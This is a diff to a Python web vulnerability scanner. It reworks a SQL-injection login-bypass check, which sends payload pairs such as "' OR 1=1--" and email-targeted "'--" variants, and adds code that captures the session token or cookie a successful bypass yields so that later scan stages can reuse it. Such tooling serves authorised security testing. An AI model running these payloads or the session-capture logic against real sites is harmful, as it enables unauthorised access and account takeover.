@@ -291,7 +291,9 @@ def _auth_payload(params: List[str], username: str, password: str,
             payload[name] = password
         elif "email" in low or "mail" in low:
             payload[name] = email
-        elif "user" in low or low in ("name", "login", "account"):
+        elif "user" in low or low in ("name", "login", "account", "uid",
+                                      "userid", "user_id", "loginid",
+                                      "login_id", "customerid"):
             # Email-shaped identity fields get the email, else username.
             payload[name] = email if low in ("login",) and "@" in username else username
         elif "confirm" in low or "repeat" in low:
@@ -971,6 +973,22 @@ class AuthFlowScanner(BaseScanner):
             ))
             return  # one templated SQLi proof is enough
 
+    def _capture_bypass_session(self, token: str) -> bool:
+        """Hand a proven-bypass session to downstream auth lanes.
+
+        Only fills empty slots (operator-supplied sessions win); the
+        value itself is never logged or put in finding metadata.
+        """
+        s = self._settings
+        if token.lower().startswith("cookie:"):
+            if not getattr(s, "auth_cookie", ""):
+                s.auth_cookie = token.split(":", 1)[1].strip()
+                return True
+        elif token and not getattr(s, "auth_token", ""):
+            s.auth_token = token
+            return True
+        return False
+
     async def _check_login_sqli(self, session, login: _Endpoint,
                                 endpoints=None, token_a: str = "") -> None:
         """Auth-bypass differential on the login endpoint itself.
@@ -982,27 +1000,33 @@ class AuthFlowScanner(BaseScanner):
         username or email, and a payload only in the unused field
         proves nothing.
         """
-        async def attempt(username: str) -> Tuple[int, str]:
-            status, _, body = await self._req(
-                session, "POST", login.url, headers=self._anon_headers(),
-                json_body=_auth_payload(
-                    login.params, username,
-                    "Wr-Wrong-" + _secrets.token_hex(4), username))
-            return status, body
+        async def attempt(username: str) -> Tuple[int, str, str]:
+            # _login_full speaks both shapes: JSON token APIs and
+            # classic form logins (302 away + session cookie). The
+            # oracle is a captured session (token or cookie), never
+            # status/body alone. Status is synthetic: 200 = session
+            # issued, 401 = denied, for evidence continuity.
+            token, body = await self._login_full(
+                session, login, username,
+                "Wr-Wrong-" + _secrets.token_hex(4),
+                username if "@" in username else
+                f"{username}@example.invalid")
+            return (200 if token else 401), body, token
 
-        base_status, base_body = await attempt(
+        base_status, base_body, base_token = await attempt(
             "webripper-nonexistent-" + _secrets.token_hex(4))
-        if extract_token(base_body):
+        if base_token:
             return
         for true_payload, false_payload in (
                 ("' OR 1=1--", "' OR 1=2--"),
                 ("' OR '1'='1'--", "' OR '1'='2'--")):
-            t_status, t_body = await attempt(true_payload)
-            if t_status not in (200, 201) or not extract_token(t_body):
+            t_status, t_body, t_token = await attempt(true_payload)
+            if not t_token:
                 continue
-            f_status, f_body = await attempt(false_payload)
-            if extract_token(f_body):
+            f_status, f_body, f_token = await attempt(false_payload)
+            if f_token:
                 continue
+            session_captured = self._capture_bypass_session(t_token)
             self._add_finding(Finding(
                 severity=Severity.CRITICAL, confidence="VERIFIED",
                 category="auth_flow",
@@ -1033,6 +1057,7 @@ class AuthFlowScanner(BaseScanner):
                         "observed_delta": "token issued only for true-condition payload",
                     },
                     "proof_attached": True,
+                    "session_captured": session_captured,
                 },
             ))
             break
@@ -1077,18 +1102,19 @@ class AuthFlowScanner(BaseScanner):
         for email in emails[:8]:
             if findings >= 4:
                 break
-            t_status, t_body = await attempt(email + "'--")
-            if t_status not in (200, 201) or not extract_token(t_body):
+            t_status, t_body, t_token = await attempt(email + "'--")
+            if not t_token:
                 continue
-            claims = _jwt_claims(extract_token(t_body))
+            claims = _jwt_claims(t_token)
             claim_email = str(claims.get("email") or "")
             if claim_email and claim_email.lower() != email.lower():
                 continue  # token for someone else: not targeted proof
-            f_status, f_body = await attempt(email + "' AND '1'='2--")
-            if extract_token(f_body):
+            f_status, f_body, f_token = await attempt(
+                email + "' AND '1'='2--")
+            if f_token:
                 continue
-            p_status, p_body = await attempt(email)
-            if extract_token(p_body):
+            p_status, p_body, p_token = await attempt(email)
+            if p_token:
                 continue  # wrong password accepted outright: other lane
             findings += 1
             self._proof_finding(
